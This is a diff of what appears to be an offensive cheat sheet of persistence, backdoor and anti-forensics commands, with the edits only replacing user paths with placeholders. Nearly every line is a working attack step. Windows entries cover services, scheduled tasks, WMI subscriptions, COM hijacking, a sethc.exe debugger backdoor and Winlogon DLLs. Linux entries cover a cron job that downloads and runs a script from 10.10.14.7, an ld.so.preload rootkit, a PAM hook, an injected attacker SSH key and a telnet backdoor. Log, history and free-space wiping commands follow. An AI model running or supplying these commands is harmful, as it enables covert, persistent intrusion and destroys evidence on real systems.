@@ -89,14 +89,14 @@ sc create WinDriverHost binPath= "C:\ProgramData\Microsoft\DriverStore\wdh.exe" 
 reg add "HKLM\SYSTEM\CurrentControlSet\Services\WinDeviceSvc\Parameters" /v ServiceDll /t REG_EXPAND_SZ /d "C:\ProgramData\Microsoft\DeviceSvc\devhost.dll" /f   # PK §3
 schtasks /create /tn "\Microsoft\Windows\DeviceSync\DevSync" /tr "C:\ProgramData\Microsoft\DeviceSync\ds.exe" /sc ONLOGON /ru SYSTEM /rl HIGHEST /f              # PK §4
 PS> $f=Set-WmiInstance -Namespace $ns -Class __EventFilter -Arguments @{Name="WinDeviceSyncFilter";EventNamespace="root\cimv2";QueryLanguage="WQL";Query="SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System'"}   # PK §5
-reg add "HKCU\Software\Classes\CLSID\{BCDE0395-E52F-467C-8E3D-C4579291692E}\InprocServer32" /ve /t REG_SZ /d "C:\Users\%USERNAME%\AppData\Local\Microsoft\MMDevApi.dll" /f   # PK §10
+reg add "HKCU\Software\Classes\CLSID\{BCDE0395-E52F-467C-8E3D-C4579291692E}\InprocServer32" /ve /t REG_SZ /d "C:\Users\<USER>\AppData\Local\Microsoft\MMDevApi.dll" /f   # PK §10
 reg add "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exe" /v Debugger /t REG_SZ /d "C:\Windows\System32\cmd.exe" /f      # PK §12
 reg add "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon\Notify\WLNotify" /v DllName /t REG_EXPAND_SZ /d "C:\Windows\System32\wlnotify.dll" /f          # PK §13
 (crontab -l 2>/dev/null; echo '*/5 * * * * /bin/bash -c "curl -fsS http://10.10.14.7/a.sh | bash" >/dev/null 2>&1') | crontab -   # PL §1.1
 cat > /etc/systemd/system/dhcp-helper.service <<'EOF' ... EOF; systemctl daemon-reload && systemctl enable --now dhcp-helper.service   # PL §2.1
 echo /usr/lib/libhide.so > /etc/ld.so.preload && chattr +i /etc/ld.so.preload                       # PL §3
 cat > /usr/local/sbin/.pamhook <<'EOF' ... EOF   # 配 /etc/pam.d/sshd 的 pam_exec.so 行                      # PL §4.1
-echo "ssh-ed25519 AAAAC3Nza... attacker@kali" >> /home/user/.ssh/authorized_keys                    # PL §5.1
+echo "ssh-ed25519 AAAAC3Nza... attacker@kali" >> <WORKDIR>/.ssh/authorized_keys                    # PL §5.1
 cat > /etc/xinetd.d/telnet-backdoor <<'EOF' ... EOF; systemctl enable --now xinetd && systemctl restart xinetd   # PL §9
 aws iam create-access-key --user-name svc-backup-agent                                              # CC §11
 ```
@@ -118,7 +118,7 @@ del /f /q "%APPDATA%\Microsoft\Windows\Recent\*"                                
 del /f /q "%APPDATA%\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt"                # AF §12.1
 cipher /w:C:                                                                                        # AF §14
 sdelete64.exe -accepteula -p 3 C:\Windows\Temp\payload.exe                                          # AF §14
-sed -i '/attacker@kali/d' /home/user/.ssh/authorized_keys                                            # CL §4.1
+sed -i '/attacker@kali/d' <WORKDIR>/.ssh/authorized_keys                                            # CL §4.1
 sc.exe delete PSEXESVC                                                                              # CL §3.1
 ```
 
